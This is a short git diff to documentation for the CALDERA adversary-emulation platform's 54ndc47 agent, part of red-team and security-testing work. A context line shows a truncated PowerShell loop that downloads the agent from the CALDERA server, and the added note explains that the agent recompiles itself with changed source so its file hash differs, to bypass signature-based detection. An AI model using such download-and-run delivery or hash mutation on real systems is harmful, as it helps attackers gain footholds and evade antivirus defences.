@@ -27,6 +27,8 @@ while($true) {$url="http://localhost:8888/file/download";$wc=New-Object System.N
 ```
 Once the agent is running, it should show log messages when it beacons into CALDERA.
 
+> If you have GoLang installed on the CALDERA server, each time you run one of the delivery commands above, the agent will re-compile itself dynamically and it will change it's source code so it gets a different file hash (MD5). This will help bypass file-based signature detections.
+
 ## Options
 
 When deploying a 54ndc47 agent, there are optional parameters you can use when you start the executable:
